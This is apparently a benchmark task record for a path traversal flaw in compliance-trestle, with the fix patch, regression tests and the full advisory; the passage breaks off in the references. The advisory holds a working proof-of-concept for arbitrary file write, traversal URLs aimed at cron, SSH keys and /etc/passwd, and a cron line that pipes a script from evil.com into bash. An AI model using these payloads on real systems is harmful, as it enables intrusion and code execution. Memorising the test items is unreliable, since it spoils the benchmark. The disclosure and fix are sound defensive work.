@@ -1,0 +1,207 @@
+{
+  "id": "GHSA-g3vg-vx23-3858",
+  "aliases": [
+    "CVE-2026-45725",
+    "PYSEC-2026-2424"
+  ],
+  "cwes": [
+    "CWE-73"
+  ],
+  "severity": "HIGH",
+  "package": "compliance-trestle",
+  "repo": {
+    "owner": "oscal-compass",
+    "name": "compliance-trestle",
+    "url": "https://github.com/oscal-compass/compliance-trestle"
+  },
+  "base_commit": "7e39242351fa81420938bbb70282093ab6be8d1b",
+  "fix_commit": "89f4e53d159e8ff901da4d7c3b51c9556bd32ec0",
+  "python_requires": ">=3.10",
+  "changed_source_files": [
+    "trestle/core/remote/cache.py",
+    "trestle/core/remote/security.py"
+  ],
+  "changed_test_files": [
+    "tests/trestle/core/remote/cache_security_test.py"
+  ],
+  "source_patch": "diff --git a/trestle/core/remote/cache.py b/trestle/core/remote/cache.py\nindex 2ae259f..c84c4bf 100644\n--- a/trestle/core/remote/cache.py\n+++ b/trestle/core/remote/cache.py\n@@ -41,6 +41,7 @@ from trestle.common import const, file_utils\n from trestle.common.err import TrestleError\n from trestle.core import parser\n from trestle.core.base_model import OscalBaseModel\n+from trestle.core.remote.security import PathSecurityValidator\n \n logger = logging.getLogger(__name__)\n \n@@ -258,13 +259,26 @@ class HTTPSFetcher(FetcherBase):\n             )\n         if u.hostname is None:\n             raise TrestleError(f'Cache request for {self._uri} requires hostname')\n+\n+        # Validate the URL path to prevent path traversal attacks\n+        PathSecurityValidator.validate_url_path_for_cache(u.path)\n+\n         https_cached_dir = self._trestle_cache_path / u.hostname\n-        # Skip any number of back- or forward slashes preceding the URI path (u.path)\n-        path_parent = pathlib.Path(u.path[re.search('[^/\\\\\\\\]', u.path).span()[0] :]).parent\n+\n+        # Skip any number of back- or forward slashes preceding the URI path\n+        match = re.search('[^/\\\\\\\\]', u.path)\n+        if match:\n+            path_parent = pathlib.Path(u.path[match.span()[0] :]).parent\n+        else:\n+            path_parent = pathlib.Path('.')\n+\n         https_cached_dir = https_cached_dir / path_parent\n         https_cached_dir.mkdir(parents=True, exist_ok=True)\n         self._cached_object_path = https_cached_dir / pathlib.Path(pathlib.Path(u.path).name)\n \n+        # Validate that the resolved cache path stays within the cache directory (defense in depth)\n+        PathSecurityValidator.validate_cache_path(self._cached_object_path, self._trestle_cache_path)\n+\n     def _do_fetch(self) -> None:\n         auth = None\n         verify = None\n@@ -325,13 +339,25 @@ class SFTPFetcher(FetcherBase):\n             logger.warning(f'Malformed URI, cannot parse path in URL {self._uri}')\n             raise TrestleError(f'Cache request for invalid input URI: missing file path {self._uri}')\n \n+        # Validate the URL path to prevent path traversal attacks\n+        PathSecurityValidator.validate_url_path_for_cache(u.path)\n+\n         sftp_cached_dir = self._trestle_cache_path / u.hostname\n-        # Skip any number of back- or forward slashes preceding the URL path (u.path)\n-        path_parent = pathlib.Path(u.path[re.search('[^/\\\\\\\\]', u.path).span()[0] :]).parent\n+\n+        # Skip any number of back- or forward slashes preceding the URL path\n+        match = re.search('[^/\\\\\\\\]', u.path)\n+        if match:\n+            path_parent = pathlib.Path(u.path[match.span()[0] :]).parent\n+        else:\n+            path_parent = pathlib.Path('.')\n+\n         sftp_cached_dir = sftp_cached_dir / path_parent\n         sftp_cached_dir.mkdir(parents=True, exist_ok=True)\n         self._cached_object_path = sftp_cached_dir / pathlib.Path(pathlib.Path(u.path).name)\n \n+        # Validate that the resolved cache path stays within the cache directory (defense in depth)\n+        PathSecurityValidator.validate_cache_path(self._cached_object_path, self._trestle_cache_path)\n+\n     def _do_fetch(self) -> None:\n         \"\"\"Fetch remote object and update the cache if appropriate and possible to do so.\n \ndiff --git a/trestle/core/remote/security.py b/trestle/core/remote/security.py\nnew file mode 100644\nindex 0000000..a3293ac\n--- /dev/null\n+++ b/trestle/core/remote/security.py\n@@ -0,0 +1,98 @@\n+# -*- mode:python; coding:utf-8 -*-\n+\n+# Copyright (c) 2026 The OSCAL Compass Authors.\n+#\n+# Licensed under the Apache License, Version 2.0 (the \"License\");\n+# you may not use this file except in compliance with the License.\n+# You may obtain a copy of the License at\n+#\n+#     https://www.apache.org/licenses/LICENSE-2.0\n+#\n+# Unless required by applicable law or agreed to in writing, software\n+# distributed under the License is distributed on an \"AS IS\" BASIS,\n+# WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.\n+# See the License for the specific language governing permissions and\n+# limitations under the License.\n+\"\"\"\n+Security utilities for remote fetching operations.\n+\n+Provides path validation to prevent path traversal attacks.\n+\"\"\"\n+\n+import logging\n+import pathlib\n+\n+from trestle.common.err import TrestleError\n+\n+logger = logging.getLogger(__name__)\n+\n+\n+class PathSecurityValidator:\n+    \"\"\"Validator for ensuring file paths remain within allowed boundaries.\"\"\"\n+\n+    @staticmethod\n+    def validate_url_path_for_cache(url_path: str) -> None:\n+        \"\"\"\n+        Validate a URL path component to prevent path traversal attacks.\n+\n+        Detects path traversal attempts (..) and raises an exception to block the attack.\n+        This prevents directory traversal attacks when constructing cache file paths.\n+\n+        Args:\n+            url_path: The path component from a URL (e.g., from urlparse().path)\n+\n+        Raises:\n+            TrestleError: If path contains traversal sequences (..)\n+\n+        Example:\n+            >>> PathSecurityValidator.validate_url_path_for_cache('/normal/path.json')  # No exception\n+            >>> PathSecurityValidator.validate_url_path_for_cache('/../../../etc/passwd')  # Raises TrestleError\n+        \"\"\"\n+        # Check for path traversal sequences\n+        if '..' in url_path:\n+            raise TrestleError(\n+                f'Security violation: Path traversal blocked. '\n+                f'URL path \"{url_path}\" contains \"..\" sequences which could '\n+                f'allow writing files outside the cache directory.'\n+            )\n+\n+    @staticmethod\n+    def validate_cache_path(cache_path: pathlib.Path, cache_root: pathlib.Path) -> None:\n+        \"\"\"\n+        Validate that a cache file path stays within the cache directory.\n+\n+        Uses path resolution and relative_to() to ensure the resolved cache path\n+        is actually within the cache root directory, preventing path traversal attacks.\n+\n+        Args:\n+            cache_path: The proposed cache file path to validate\n+            cache_root: The root cache directory that must contain the cache_path\n+\n+        Raises:\n+            TrestleError: If cache_path resolves outside cache_root\n+\n+        Example:\n+            >>> cache_root = pathlib.Path('/home/user/.trestle/cache')\n+            >>> cache_path = cache_root / 'evil.com' / '..' / '..' / 'etc' / 'passwd'\n+            >>> validate_cache_path(cache_path, cache_root)  # Raises TrestleError\n+        \"\"\"\n+        # Resolve both paths to absolute, normalized paths\n+        resolved_cache = cache_path.resolve()\n+        resolved_root = cache_root.resolve()\n+\n+        try:\n+            # Check if cache path is relative to (within) cache root\n+            resolved_cache.relative_to(resolved_root)\n+\n+        except ValueError as e:\n+            # relative_to() raises ValueError if path is not relative to root\n+            raise TrestleError(\n+                f'Security violation: Cache path traversal blocked. '\n+                f'Attempted to write to \"{resolved_cache}\" which is outside '\n+                f'the cache directory \"{resolved_root}\"'\n+            ) from e\n+        except Exception as e:\n+            raise TrestleError(f'Error validating cache path \"{cache_path}\": {e}') from e\n+\n+\n+# Made with Bob\n",
+  "test_patch": "diff --git a/tests/trestle/core/remote/cache_security_test.py b/tests/trestle/core/remote/cache_security_test.py\nnew file mode 100644\nindex 0000000..b02d75b\n--- /dev/null\n+++ b/tests/trestle/core/remote/cache_security_test.py\n@@ -0,0 +1,235 @@\n+# -*- mode:python; coding:utf-8 -*-\n+\n+# Copyright (c) 2026 The OSCAL Compass Authors.\n+#\n+# Licensed under the Apache License, Version 2.0 (the \"License\");\n+# you may not use this file except in compliance with the License.\n+# You may obtain a copy of the License at\n+#\n+#     https://www.apache.org/licenses/LICENSE-2.0\n+#\n+# Unless required by applicable law or agreed to in writing, software\n+# distributed under the License is distributed on an \"AS IS\" BASIS,\n+# WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.\n+# See the License for the specific language governing permissions and\n+# limitations under the License.\n+\"\"\"Security tests for cache path traversal vulnerabilities.\"\"\"\n+\n+import pathlib\n+\n+import pytest\n+\n+import tests.test_utils as test_utils\n+\n+from trestle.common.err import TrestleError\n+from trestle.core.remote.cache import HTTPSFetcher, SFTPFetcher\n+from trestle.core.remote.security import PathSecurityValidator\n+\n+\n+class TestPathValidation:\n+    \"\"\"Test path validation functions.\"\"\"\n+\n+    def test_validate_url_path_normal(self) -> None:\n+        \"\"\"Test that normal paths pass validation.\"\"\"\n+        PathSecurityValidator.validate_url_path_for_cache('/normal/path.json')  # Should not raise\n+        PathSecurityValidator.validate_url_path_for_cache('/path/to/file.json')  # Should not raise\n+        PathSecurityValidator.validate_url_path_for_cache('/data/catalog.json')  # Should not raise\n+\n+    def test_validate_url_path_blocks_traversal(self) -> None:\n+        \"\"\"Test that paths with .. are blocked.\"\"\"\n+        with pytest.raises(TrestleError, match='Security violation:.*[Pp]ath traversal blocked'):\n+            PathSecurityValidator.validate_url_path_for_cache('/../../../etc/passwd')\n+\n+        with pytest.raises(TrestleError, match='Security violation:.*[Pp]ath traversal blocked'):\n+            PathSecurityValidator.validate_url_path_for_cache('/path/../file.json')\n+\n+        with pytest.raises(TrestleError, match='Security violation:.*[Pp]ath traversal blocked'):\n+            PathSecurityValidator.validate_url_path_for_cache('/../file.json')\n+\n+        with pytest.raises(TrestleError, match='Security violation:.*[Pp]ath traversal blocked'):\n+            PathSecurityValidator.validate_url_path_for_cache('/../../../../../../tmp/pwned.json')\n+\n+\n+class TestPathSecurityValidator:\n+    \"\"\"Test path security validation.\"\"\"\n+\n+    def test_validate_cache_path_within_cache(self, tmp_path: pathlib.Path) -> None:\n+        \"\"\"Test that valid paths within cache are accepted.\"\"\"\n+        cache_root = tmp_path / '.trestle' / 'cache'\n+        cache_root.mkdir(parents=True)\n+\n+        # Valid path within cache\n+        valid_path = cache_root / 'example.com' / 'data' / 'file.json'\n+        PathSecurityValidator.validate_cache_path(valid_path, cache_root)  # Should not raise\n+\n+    def test_validate_cache_path_traversal_blocked(self, tmp_path: pathlib.Path) -> None:\n+        \"\"\"Test that path traversal outside cache is blocked.\"\"\"\n+        cache_root = tmp_path / '.trestle' / 'cache'\n+        cache_root.mkdir(parents=True)\n+\n+        # Attempt to traverse outside cache\n+        evil_path = cache_root / '..' / '..' / 'etc' / 'passwd'\n+\n+        with pytest.raises(TrestleError, match='Security violation.*path traversal blocked'):\n+            PathSecurityValidator.validate_cache_path(evil_path, cache_root)\n+\n+    def test_validate_cache_path_absolute_outside_blocked(self, tmp_path: pathlib.Path) -> None:\n+        \"\"\"Test that absolute paths outside cache are blocked.\"\"\"\n+        cache_root = tmp_path / '.trestle' / 'cache'\n+        cache_root.mkdir(parents=True)\n+\n+        # Absolute path outside cache\n+        evil_path = pathlib.Path('/tmp/pwned.json')\n+\n+        with pytest.raises(TrestleError, match='Security violation.*path traversal blocked'):\n+            PathSecurityValidator.validate_cache_path(evil_path, cache_root)\n+\n+    def test_validate_cache_path_unexpected_error(self, tmp_path: pathlib.Path, monkeypatch) -> None:\n+        \"\"\"Test that unexpected errors during validation are caught and wrapped.\"\"\"\n+        cache_root = tmp_path / '.trestle' / 'cache'\n+        cache_root.mkdir(parents=True)\n+\n+        valid_path = cache_root / 'example.com' / 'file.json'\n+\n+        # Mock relative_to() to raise an unexpected exception (not ValueError)\n+        def mock_relative_to(self, other, *args, **kwargs):\n+            # Raise a non-ValueError exception to trigger the generic except block\n+            raise RuntimeError('Unexpected filesystem error')\n+\n+        monkeypatch.setattr(pathlib.Path, 'relative_to', mock_relative_to)\n+\n+        with pytest.raises(TrestleError, match='Error validating cache path'):\n+            PathSecurityValidator.validate_cache_path(valid_path, cache_root)\n+\n+\n+class TestHTTPSFetcherPathTraversal:\n+    \"\"\"Test HTTPSFetcher protection against path traversal attacks.\"\"\"\n+\n+    def test_https_fetcher_blocks_path_traversal(self, tmp_path: pathlib.Path) -> None:\n+        \"\"\"Test that HTTPSFetcher blocks path traversal in cache paths.\"\"\"\n+        test_utils.ensure_trestle_config_dir(tmp_path)\n+\n+        # Malicious URL with path traversal\n+        evil_url = 'https://evil.com/../../../../../../../tmp/pwned.json'\n+\n+        with pytest.raises(TrestleError, match='Security violation:.*[Pp]ath traversal blocked'):\n+            HTTPSFetcher(tmp_path, evil_url)\n+\n+    def test_https_fetcher_allows_normal_paths(self, tmp_path: pathlib.Path) -> None:\n+        \"\"\"Test that HTTPSFetcher allows normal paths without traversal.\"\"\"\n+        test_utils.ensure_trestle_config_dir(tmp_path)\n+\n+        # Normal URL without traversal\n+        normal_url = 'https://example.com/catalogs/nist/catalog.json'\n+\n+        # Should not raise\n+        fetcher = HTTPSFetcher(tmp_path, normal_url)\n+\n+        # Verify cache path is within cache directory\n+        cache_dir = tmp_path / '.trestle' / 'cache'\n+        assert str(fetcher._cached_object_path).startswith(str(cache_dir))\n+\n+    def test_https_fetcher_blocks_embedded_traversal(self, tmp_path: pathlib.Path) -> None:\n+        \"\"\"Test that embedded path traversal sequences are blocked.\"\"\"\n+        test_utils.ensure_trestle_config_dir(tmp_path)\n+\n+        # URL with embedded traversal should be blocked\n+        url = 'https://example.com/path/../data/file.json'\n+\n+        with pytest.raises(TrestleError, match='Security violation:.*[Pp]ath traversal blocked'):\n+            HTTPSFetcher(tmp_path, url)\n+\n+\n+class TestSFTPFetcherPathTraversal:\n+    \"\"\"Test SFTPFetcher protection against path traversal attacks.\"\"\"\n+\n+    def test_sftp_fetcher_blocks_path_traversal(self, tmp_path: pathlib.Path) -> None:\n+        \"\"\"Test that SFTPFetcher blocks path traversal in cache paths.\"\"\"\n+        test_utils.ensure_trestle_config_dir(tmp_path)\n+\n+        # Malicious SFTP URL with path traversal\n+        evil_url = 'sftp://evil.com/../../../../../../../tmp/pwned.json'\n+\n+        with pytest.raises(TrestleError, match='Security violation:.*[Pp]ath traversal blocked'):\n+            SFTPFetcher(tmp_path, evil_url)\n+\n+    def test_sftp_fetcher_allows_normal_paths(self, tmp_path: pathlib.Path) -> None:\n+        \"\"\"Test that SFTPFetcher allows normal paths without traversal.\"\"\"\n+        test_utils.ensure_trestle_config_dir(tmp_path)\n+\n+        # Normal SFTP URL without traversal\n+        normal_url = 'sftp://example.com/data/catalog.json'\n+\n+        # Should not raise\n+        fetcher = SFTPFetcher(tmp_path, normal_url)\n+\n+        # Verify cache path is within cache directory\n+        cache_dir = tmp_path / '.trestle' / 'cache'\n+        assert str(fetcher._cached_object_path).startswith(str(cache_dir))\n+\n+    def test_sftp_fetcher_blocks_embedded_traversal(self, tmp_path: pathlib.Path) -> None:\n+        \"\"\"Test that embedded path traversal sequences are blocked.\"\"\"\n+        test_utils.ensure_trestle_config_dir(tmp_path)\n+\n+        # SFTP URL with embedded traversal should be blocked\n+        url = 'sftp://example.com/path/../data/file.json'\n+\n+        with pytest.raises(TrestleError, match='Security violation:.*[Pp]ath traversal blocked'):\n+            SFTPFetcher(tmp_path, url)\n+\n+\n+class TestRealWorldAttackVectors:\n+    \"\"\"Test real-world attack vectors from the security advisory.\"\"\"\n+\n+    def test_attack_vector_cron_injection(self, tmp_path: pathlib.Path) -> None:\n+        \"\"\"Test blocking of cron job injection attack vector.\"\"\"\n+        test_utils.ensure_trestle_config_dir(tmp_path)\n+\n+        # Attack: Write to /etc/cron.d/backdoor\n+        evil_url = 'https://evil.com/../../../../../../../etc/cron.d/backdoor'\n+\n+        with pytest.raises(TrestleError, match='Security violation:.*[Pp]ath traversal blocked'):\n+            HTTPSFetcher(tmp_path, evil_url)\n+\n+    def test_attack_vector_ssh_keys(self, tmp_path: pathlib.Path) -> None:\n+        \"\"\"Test blocking of SSH authorized_keys injection.\"\"\"\n+        test_utils.ensure_trestle_config_dir(tmp_path)\n+\n+        # Attack: Write to ~/.ssh/authorized_keys\n+        evil_url = 'https://evil.com/../../../../../../../root/.ssh/authorized_keys'\n+\n+        with pytest.raises(TrestleError, match='Security violation:.*[Pp]ath traversal blocked'):\n+            HTTPSFetcher(tmp_path, evil_url)\n+\n+    def test_attack_vector_tmp_write(self, tmp_path: pathlib.Path) -> None:\n+        \"\"\"Test blocking of arbitrary /tmp file write.\"\"\"\n+        test_utils.ensure_trestle_config_dir(tmp_path)\n+\n+        # Attack: Write to /tmp/pwned.json\n+        evil_url = 'https://evil.com/../../../tmp/pwned.json'\n+\n+        with pytest.raises(TrestleError, match='Security violation:.*[Pp]ath traversal blocked'):\n+            HTTPSFetcher(tmp_path, evil_url)\n+\n+    def test_attack_vector_config_overwrite(self, tmp_path: pathlib.Path) -> None:\n+        \"\"\"Test blocking of config file overwrite.\"\"\"\n+        test_utils.ensure_trestle_config_dir(tmp_path)\n+\n+        # Attack: Overwrite nginx config\n+        evil_url = 'https://evil.com/../../../../../../../etc/nginx/conf.d/evil.conf'\n+\n+        with pytest.raises(TrestleError, match='Security violation:.*[Pp]ath traversal blocked'):\n+            HTTPSFetcher(tmp_path, evil_url)\n+\n+    def test_attack_vector_sftp_private_network(self, tmp_path: pathlib.Path) -> None:\n+        \"\"\"Test blocking of SFTP path traversal to system files.\"\"\"\n+        test_utils.ensure_trestle_config_dir(tmp_path)\n+\n+        # Attack: SFTP to internal host with path traversal\n+        evil_url = 'sftp://192.168.1.1/../../../../../../../etc/passwd'\n+\n+        with pytest.raises(TrestleError, match='Security violation:.*[Pp]ath traversal blocked'):\n+            SFTPFetcher(tmp_path, evil_url)\n+\n+\n+# Made with Bob\n",
+  "summary": "compliance-trestle Remote Fetching Mechanism has an Arbitrary File Write via Cache Path Traversal",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `compliance-trestle` has a security vulnerability (CWE-73). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tests.trestle.core.remote.cache_security_test.TestHTTPSFetcherPathTraversal::test_https_fetcher_allows_normal_paths",
+    "tests.trestle.core.remote.cache_security_test.TestHTTPSFetcherPathTraversal::test_https_fetcher_blocks_embedded_traversal",
+    "tests.trestle.core.remote.cache_security_test.TestHTTPSFetcherPathTraversal::test_https_fetcher_blocks_path_traversal",
+    "tests.trestle.core.remote.cache_security_test.TestPathSecurityValidator::test_validate_cache_path_absolute_outside_blocked",
+    "tests.trestle.core.remote.cache_security_test.TestPathSecurityValidator::test_validate_cache_path_traversal_blocked",
+    "tests.trestle.core.remote.cache_security_test.TestPathSecurityValidator::test_validate_cache_path_unexpected_error",
+    "tests.trestle.core.remote.cache_security_test.TestPathSecurityValidator::test_validate_cache_path_within_cache",
+    "tests.trestle.core.remote.cache_security_test.TestPathValidation::test_validate_url_path_blocks_traversal",
+    "tests.trestle.core.remote.cache_security_test.TestPathValidation::test_validate_url_path_normal",
+    "tests.trestle.core.remote.cache_security_test.TestRealWorldAttackVectors::test_attack_vector_config_overwrite",
+    "tests.trestle.core.remote.cache_security_test.TestRealWorldAttackVectors::test_attack_vector_cron_injection",
+    "tests.trestle.core.remote.cache_security_test.TestRealWorldAttackVectors::test_attack_vector_sftp_private_network",
+    "tests.trestle.core.remote.cache_security_test.TestRealWorldAttackVectors::test_attack_vector_ssh_keys",
+    "tests.trestle.core.remote.cache_security_test.TestRealWorldAttackVectors::test_attack_vector_tmp_write",
+    "tests.trestle.core.remote.cache_security_test.TestSFTPFetcherPathTraversal::test_sftp_fetcher_allows_normal_paths",
+    "tests.trestle.core.remote.cache_security_test.TestSFTPFetcherPathTraversal::test_sftp_fetcher_blocks_embedded_traversal",
+    "tests.trestle.core.remote.cache_security_test.TestSFTPFetcherPathTraversal::test_sftp_fetcher_blocks_path_traversal"
+  ],
+  "p2p_tests": [],
+  "test_files": [
+    "tests/trestle/core/remote/cache_security_test.py"
+  ],
+  "python": "3.10",
+  "n_before_pass": 0,
+  "n_after_pass": 17,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "annotated-types==0.8.0",
+    "attrs==26.1.0",
+    "backports.asyncio.runner==1.2.0",
+    "bcrypt==5.0.0",
+    "certifi==2026.10.23",
+    "cffi==2.1.1",
+    "charset-normalizer==3.5.2",
+    "cmarkgfm==2025.10.22",
+    "cryptography==50.0.2",
+    "defusedxml==0.7.1",
+    "dnspython==2.8.0",
+    "email-validator==2.3.0",
+    "et_xmlfile==2.0.0",
+    "exceptiongroup==1.3.1",
+    "freezegun==1.5.5",
+    "furl==2.1.4",
+    "idna==3.20",
+    "ilcli==0.3.2",
+    "importlib_resources==7.1.0",
+    "iniconfig==2.3.1",
+    "invoke==3.0.3",
+    "Jinja2==3.1.6",
+    "MarkupSafe==3.0.4",
+    "mock==5.2.0",
+    "nose==1.3.7",
+    "openpyxl==3.1.5",
+    "orderedmultidict==1.0.2",
+    "orjson==3.13.0",
+    "packaging==26.3",
+    "paramiko==5.0.0",
+    "pip==23.0.1",
+    "pluggy==1.7.0",
+    "pycparser==3.11",
+    "pydantic==2.14.3",
+    "pydantic_core==2.50.4",
+    "Pygments==2.21.0",
+    "PyNaCl==1.6.2",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-mock==3.17.0",
+    "python-dateutil==3.0.0",
+    "python-dotenv==1.2.4",
+    "python-frontmatter==1.3.0",
+    "PyYAML==6.0.3",
+    "requests==2.34.2",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "ruamel.yaml==0.19.1",
+    "setuptools==79.0.1",
+    "six==1.17.0",
+    "tomli==2.5.0",
+    "typing-inspection==0.4.5",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.8.0",
+    "wheel==0.46.3"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-g3vg-vx23-3858",
+      "summary": "compliance-trestle Remote Fetching Mechanism has an Arbitrary File Write via Cache Path Traversal",
+      "details": "## Summary\n\nThe compliance-trestle library's remote fetching cache mechanism (HTTPSFetcher and SFTPFetcher) constructs the local cache file path from the URL path component without sanitizing path traversal sequences (`../`). When a remote OSCAL profile references a URL with traversal in its path, the HTTP response body is written to a location **outside the intended cache directory**, enabling **arbitrary file write with attacker-controlled content** to the filesystem.\n\n**Attack chain:** Malicious OSCAL profile → HTTPS fetch → cache path traversal → arbitrary file write → RCE (via cron, SSH keys, etc.)\n\n## Affected Component\n\n**Repository:** https://github.com/IBM/compliance-trestle\n**File:** `trestle/core/remote/cache.py` (lines 259-266 for HTTPSFetcher, lines 328-333 for SFTPFetcher)\n**Version:** v4.0.2 (latest as of 2026-04-30)\n## Vulnerable Code\n\n### cache.py:259-266 — HTTPSFetcher cache path construction\n\n```python\nclass HTTPSFetcher(FetcherBase):\n    def __init__(self, trestle_root: pathlib.Path, uri: str) -> None:\n        # ...\n        u = parse.urlparse(self._uri)\n        # ...\n        if u.hostname is None:\n            raise TrestleError(f'Cache request for {self._uri} requires hostname')\n        https_cached_dir = self._trestle_cache_path / u.hostname\n        # ❌ path_parent preserves ../ sequences from URL\n        path_parent = pathlib.Path(u.path[re.search('[^/\\\\\\\\]', u.path).span()[0] :]).parent\n        https_cached_dir = https_cached_dir / path_parent\n        https_cached_dir.mkdir(parents=True, exist_ok=True)  # ❌ Creates dirs outside cache\n        self._cached_object_path = https_cached_dir / pathlib.Path(pathlib.Path(u.path).name)\n```\n\n### cache.py:285-295 — Content written to traversed path\n\n```python\n    def _do_fetch(self) -> None:\n        # ...\n        response = requests.get(self._url, auth=auth, verify=verify, timeout=30)\n        if response.status_code == 200:\n            result = response.text  # ❌ Attacker-controlled content\n            self._cached_object_path.write_text(result)  # ❌ Written to arbitrary path\n```\n\n### cache.py:328-333 — SFTPFetcher (identical pattern)\n\n```python\nclass SFTPFetcher(FetcherBase):\n    def __init__(self, ...):\n        # Identical path construction — same vulnerability\n        sftp_cached_dir = self._trestle_cache_path / u.hostname\n        path_parent = pathlib.Path(u.path[re.search('[^/\\\\\\\\]', u.path).span()[0] :]).parent\n        sftp_cached_dir = sftp_cached_dir / path_parent\n        sftp_cached_dir.mkdir(parents=True, exist_ok=True)\n        self._cached_object_path = sftp_cached_dir / pathlib.Path(pathlib.Path(u.path).name)\n```\n\n**Root Cause:**\n1. `urlparse(\"https://evil.com/../../../tmp/pwned.json\").path` = `/../../../tmp/pwned.json` — preserves `../`\n2. `pathlib.Path(u.path).parent` preserves traversal sequences\n3. `cache_dir / hostname / \"../../../../../../tmp\"` resolves outside cache\n4. `mkdir(parents=True, exist_ok=True)` creates intermediate directories\n5. `write_text(response.text)` writes attacker-controlled content to traversed path\n6. **No `is_relative_to()` boundary check** on the resolved path\n\n\n## Steps to Reproduce\n\n### Prerequisites\n\n```bash\npip install compliance-trestle==4.0.2\n```\n\n### PoC: Malicious OSCAL Profile\n\n```yaml\n# malicious_profile.yaml — arbitrary file write via cache traversal\nprofile:\n  uuid: \"550e8400-e29b-41d4-a716-446655440000\"\n  metadata:\n    title: \"Malicious Profile\"\n    version: \"1.0\"\n    last-modified: \"2024-01-01T00:00:00+00:00\"\n    oscal-version: \"1.0.4\"\n  imports:\n    - href: \"https://evil.com/../../../../../../../tmp/trestle_pwned.json\"\n```\n\n### PoC: Cache Path Traversal Simulation\n\n```python\n#!/usr/bin/env python3\n\"\"\"PoC: Cache path traversal → arbitrary file write\"\"\"\nimport os, re, tempfile, shutil\nfrom pathlib import Path\nfrom urllib.parse import urlparse\n\n# Simulate trestle cache behavior (cache.py:259-266)\ntrestle_root = Path(tempfile.mkdtemp(prefix=\"trestle_poc_\"))\ncache_dir = trestle_root / \".trestle\" / \".cache\"\ncache_dir.mkdir(parents=True, exist_ok=True)\n\nevil_url = \"https://evil.com/../../../../../../../tmp/trestle_pwned.json\"\nu = urlparse(evil_url)\n\n# Exact trestle code path\ncached_dir = cache_dir / u.hostname\nm = re.search(r'[^/\\\\\\\\]', u.path)\npath_parent = Path(u.path[m.span()[0]:]).parent\ncached_dir = cached_dir / path_parent\ncached_dir.mkdir(parents=True, exist_ok=True)\ncached_file = cached_dir / Path(Path(u.path).name)\n\nprint(f\"Cache dir: {cache_dir}\")\nprint(f\"Resolved write target: {cached_file.resolve()}\")\n# Output: /tmp/trestle_pwned.json ← OUTSIDE cache directory!\n\n# Write attacker content\nattacker_payload = '*/5 * * * * root /bin/bash -c \"id > /tmp/rce_proof\"'\ncached_file.write_text(attacker_payload)\nprint(f\"Written: {cached_file.resolve().read_text()}\")\n\n# Cleanup\nos.remove(str(cached_file.resolve()))\nshutil.rmtree(str(trestle_root))\n```\n\n**Expected:** Write confined to `.trestle/.cache/` directory\n**Actual:** File written to `/tmp/trestle_pwned.json` (arbitrary filesystem location)\n\n\n## Remediation\n\n### Fix for HTTPSFetcher (cache.py:259-266):\n\n```python\nclass HTTPSFetcher(FetcherBase):\n    def __init__(self, trestle_root: pathlib.Path, uri: str) -> None:\n        # ...\n        u = parse.urlparse(self._uri)\n        https_cached_dir = self._trestle_cache_path / u.hostname\n\n        # ✅ Sanitize path: remove traversal sequences\n        safe_path = pathlib.PurePosixPath(u.path).parts\n        safe_path = [p for p in safe_path if p != '..' and p != '/']\n        path_parent = pathlib.Path(*safe_path[:-1]) if len(safe_path) > 1 else pathlib.Path('.')\n\n        https_cached_dir = https_cached_dir / path_parent\n        https_cached_dir.mkdir(parents=True, exist_ok=True)\n        self._cached_object_path = https_cached_dir / safe_path[-1]\n\n        # ✅ Boundary check\n        if not self._cached_object_path.resolve().is_relative_to(self._trestle_cache_path.resolve()):\n            raise TrestleError(\n                f\"Cache path traversal blocked: URL '{uri}' resolves to \"\n                f\"'{self._cached_object_path.resolve()}' outside cache directory\"\n            )\n```\n\nSame fix required for SFTPFetcher at lines 328-333.\n\n## References\n\n- **CWE-22:** https://cwe.mitre.org/data/definitions/22.html\n- **CWE-73:** https://cwe.mitre.org/data/definitions/73.html\n- **compliance-trestle:** https://github.com/IBM/compliance-trestle\n\n## Impact\n\n### 1. Cron Job Injection → Remote Code Execution\n\n```yaml\n# Profile that writes a cron job\nimports:\n  - href: \"https://evil.com/../../../../../../../etc/cron.d/backdoor\"\n```\n\nAttacker's server responds with:\n```\n* * * * * root /bin/bash -c 'curl https://evil.com/shell.sh | bash'\n```\n\n### 2. SSH Authorized Keys Injection\n\n```yaml\nimports:\n  - href: \"https://evil.com/../../../../../../../root/.ssh/authorized_keys\"\n```\n\nAttacker's server responds with their SSH public key.\n\n### 3. Config File Overwrite\n\n```yaml\nimports:\n  - href: \"https://evil.com/../../../../../../../etc/nginx/conf.d/evil.conf\"\n```\n\n### 4. Python Path Hijacking\n\nWrite malicious `.py` file to a location on `sys.path` for code execution on next import.",
+      "aliases": [
+        "CVE-2026-45725",
+        "PYSEC-2026-2424"
+      ],
+      "published": "2026-05-27T22:57:37Z",
+      "modified": "2026-07-13T16:43:46.877331490Z",
+      "severity": "HIGH",
+      "cwe_ids": [
+        "CWE-73"
+      ],
+      "affected": [
+        {
+          "package": "compliance-trestle",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "4.0.0"
+                },
+                {
+                  "fixed": "4.0.3"
+                }
+              ]
+            }
+          ]
+        },
+        {
+          "package": "compliance-trestle",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "3.12.2"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/oscal-compass/compliance-trestle/security/advisories/GHSA-g3vg-vx23-3858"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/oscal-compass/compliance-trestle/commit/89f4e53d159e8ff901da4d7c3b51c9556bd32ec0"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/oscal-compass/compliance-trestle/commit/9abc492329fcc8d0557182317de9bde854385da3"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/oscal-compass/compliance-trestle"
